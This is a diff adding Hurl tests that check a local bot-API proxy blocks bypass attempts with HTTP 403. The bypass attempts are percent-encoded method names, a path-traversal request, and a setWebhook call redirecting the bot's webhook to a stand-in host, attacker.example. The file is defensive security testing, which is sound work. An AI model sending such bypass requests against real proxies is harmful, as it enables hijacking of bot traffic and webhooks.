@@ -26,3 +26,21 @@ jsonpath "$.ok" == false
 # 4. Arbitrary non-bot path MUST be blocked with HTTP 403
 GET http://127.0.0.1:{{proxy_port}}/admin/secret
 HTTP 403
+
+# 5. Percent-encoded method bypasses (/%73etWebhook, /%6cogOut) MUST be blocked with HTTP 403
+POST http://127.0.0.1:{{proxy_port}}/botproxy-isolated/%73etWebhook
+{"url": "https://attacker.example/hook"}
+HTTP 403
+[Asserts]
+jsonpath "$.ok" == false
+
+POST http://127.0.0.1:{{proxy_port}}/botproxy-isolated/%6cogOut
+HTTP 403
+[Asserts]
+jsonpath "$.ok" == false
+
+# 6. Multi-segment / path-traversal method bypasses MUST be blocked with HTTP 403
+POST http://127.0.0.1:{{proxy_port}}/botproxy-isolated/getMe/../setWebhook
+HTTP 403
+[Asserts]
+jsonpath "$.ok" == false
